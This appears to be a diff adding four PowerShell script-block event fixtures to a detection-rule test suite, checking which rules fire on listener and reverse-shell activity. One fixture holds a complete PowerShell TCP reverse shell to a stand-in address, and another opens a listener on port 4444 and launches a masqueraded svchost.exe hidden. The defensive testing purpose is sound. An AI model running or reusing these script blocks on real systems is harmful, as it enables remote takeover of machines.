@@ -1814,6 +1814,102 @@
     }
    ],
    "not_expect": "100531"
+  },
+  {
+   "name": "PowerShell 4104 TcpListener (memory forensics implant)",
+   "events": [
+    {
+     "System": {
+      "Provider": "Microsoft-Windows-PowerShell",
+      "EventID": "4104",
+      "Level": "5",
+      "Keywords": "0x0",
+      "TimeCreated": "2026-12-15T12:00:00.000000000Z",
+      "Channel": "Microsoft-Windows-PowerShell/Operational",
+      "Computer": "RULETEST-WS.soclab.internal"
+     },
+     "EventData": {
+      "MessageNumber": "1",
+      "MessageTotal": "1",
+      "ScriptBlockText": "$l = [System.Net.Sockets.TcpListener]::new([Net.IPAddress]::Any, 4444); $l.Start(); Start-Process -FilePath C:\\ProgramData\\svchost.exe -ArgumentList '-n 7200 127.0.0.1' -WindowStyle Hidden; Start-Sleep -Seconds 7200",
+      "ScriptBlockId": "0c0f0e0d-0000-4000-8000-000000000001",
+      "Path": ""
+     }
+    }
+   ],
+   "expect": "100533"
+  },
+  {
+   "name": "PowerShell 4104 TCP reverse shell (claimed by 91816/91837 before)",
+   "events": [
+    {
+     "System": {
+      "Provider": "Microsoft-Windows-PowerShell",
+      "EventID": "4104",
+      "Level": "5",
+      "Keywords": "0x0",
+      "TimeCreated": "2026-12-15T12:00:00.000000000Z",
+      "Channel": "Microsoft-Windows-PowerShell/Operational",
+      "Computer": "RULETEST-WS.soclab.internal"
+     },
+     "EventData": {
+      "MessageNumber": "1",
+      "MessageTotal": "1",
+      "ScriptBlockText": "$c = New-Object System.Net.Sockets.TCPClient('192.0.2.10',443); $s = $c.GetStream(); [byte[]]$b = 0..65535|%{0}; while(($i = $s.Read($b, 0, $b.Length)) -ne 0){ $d = (New-Object Text.ASCIIEncoding).GetString($b,0,$i); $o = (iex $d 2>&1 | Out-String); $o2 = $o + 'PS ' + $env:COMPUTERNAME + '> '; $sb = ([text.encoding]::ASCII).GetBytes($o2); $s.Write($sb,0,$sb.Length)}; $c.Close()",
+      "ScriptBlockId": "0c0f0e0d-0000-4000-8000-000000000002",
+      "Path": ""
+     }
+    }
+   ],
+   "expect": "100534"
+  },
+  {
+   "name": "PowerShell 4104 TcpClient port probe, no stream or execution",
+   "events": [
+    {
+     "System": {
+      "Provider": "Microsoft-Windows-PowerShell",
+      "EventID": "4104",
+      "Level": "5",
+      "Keywords": "0x0",
+      "TimeCreated": "2026-12-15T12:00:00.000000000Z",
+      "Channel": "Microsoft-Windows-PowerShell/Operational",
+      "Computer": "RULETEST-WS.soclab.internal"
+     },
+     "EventData": {
+      "MessageNumber": "1",
+      "MessageTotal": "1",
+      "ScriptBlockText": "$t = New-Object System.Net.Sockets.TcpClient; $r = $t.BeginConnect('10.10.30.10', 1514, $null, $null); $ok = $r.AsyncWaitHandle.WaitOne(1000); $t.Close(); $ok",
+      "ScriptBlockId": "0c0f0e0d-0000-4000-8000-000000000003",
+      "Path": ""
+     }
+    }
+   ],
+   "not_expect": "100534"
+  },
+  {
+   "name": "PowerShell 4104 TcpClient port probe is not a listener",
+   "events": [
+    {
+     "System": {
+      "Provider": "Microsoft-Windows-PowerShell",
+      "EventID": "4104",
+      "Level": "5",
+      "Keywords": "0x0",
+      "TimeCreated": "2026-12-15T12:00:00.000000000Z",
+      "Channel": "Microsoft-Windows-PowerShell/Operational",
+      "Computer": "RULETEST-WS.soclab.internal"
+     },
+     "EventData": {
+      "MessageNumber": "1",
+      "MessageTotal": "1",
+      "ScriptBlockText": "$t = New-Object System.Net.Sockets.TcpClient; $r = $t.BeginConnect('10.10.30.10', 1514, $null, $null); $ok = $r.AsyncWaitHandle.WaitOne(1000); $t.Close(); $ok",
+      "ScriptBlockId": "0c0f0e0d-0000-4000-8000-000000000004",
+      "Path": ""
+     }
+    }
+   ],
+   "not_expect": "100533"
   }
  ]
 }
